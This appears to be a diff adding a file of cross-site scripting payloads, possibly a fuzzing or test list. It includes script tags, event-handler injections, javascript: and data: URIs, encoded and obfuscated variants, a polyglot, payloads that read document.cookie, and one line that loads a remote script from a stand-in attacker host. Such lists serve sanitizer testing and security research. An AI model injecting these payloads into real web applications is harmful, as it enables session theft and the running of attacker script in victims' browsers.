@@ -1,0 +1,49 @@
+<script>alert(1)</script>
+<script>alert(document.cookie)</script>
+<SCRIPT>alert('XSS')</SCRIPT>
+<img src=x onerror=alert(1)>
+<img src=x onerror="alert(document.domain)">
+<img/src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<body onload=alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<a href="javascript:alert(1)">click</a>
+<a href="javascript:alert(document.cookie)">x</a>
+javascript:alert(1)
+<input autofocus onfocus=alert(1)>
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<details open ontoggle=alert(1)>
+<marquee onstart=alert(1)>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+" onmouseover="alert(1)
+' onmouseover='alert(1)
+"><svg/onload=alert(1)>
+</title><script>alert(1)</script>
+</textarea><script>alert(1)</script>
+<img src=`x`onerror=alert(1)>
+<img src=x:alert(alt) onerror=eval(src) alt=1>
+<math><mtext><script>alert(1)</script></mtext></math>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+<a href="&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;:alert(1)">x</a>
+<a href="jav&#x09;ascript:alert(1)">x</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>
+<iframe src="data:text/html,<script>alert(1)</script>"></iframe>
+javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/`/+/onmouseover=1/+/[*/[]/+alert(1)//'>
+<script>eval(atob('YWxlcnQoMSk='))</script>
+<div style="background:url(javascript:alert(1))">
+<x onclick=alert(1)>click</x>
+<form action="javascript:alert(1)"><input type=submit>
+<object data="javascript:alert(1)">
+<embed src="javascript:alert(1)">
+<img src=x oNeRrOr=alert(1)>
+<ScRiPt>alert(String.fromCharCode(88,83,83))</ScRiPt>
+<script src=//evil.example/x.js></script>
+"><body/onpageshow=alert(1)>
